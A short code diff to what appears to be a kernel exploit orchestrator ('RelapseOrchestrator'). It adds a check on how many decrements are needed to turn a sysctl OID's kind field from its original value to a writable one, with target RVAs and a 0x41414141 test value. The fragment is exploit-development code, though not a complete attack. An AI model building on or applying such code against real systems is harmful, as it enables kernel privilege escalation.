@@ -933,6 +933,15 @@ class RelapseOrchestrator(RelapseStageMixin):
     def _arm_oid(self, tag, group_ids, group_count, target1_rva, target2_rva,
                  sysctl_name):
         TEST_VAL = 0x41414141
+        required_decrements = (
+            (self.ro['oid_original_kind'] >> 24) -
+            (self.ro['oid_writable_kind'] >> 24)
+        )
+        if group_count - 2 < required_decrements:
+            raise RuntimeError(
+                f'{tag}: need {required_decrements} cancel heads, '
+                f'have at most {group_count - 2} (increase waiters to {required_decrements + 2}+)'
+            )
 
         for attempt in range(5):
             print(f'  [{tag}] attempt {attempt+1}/5')
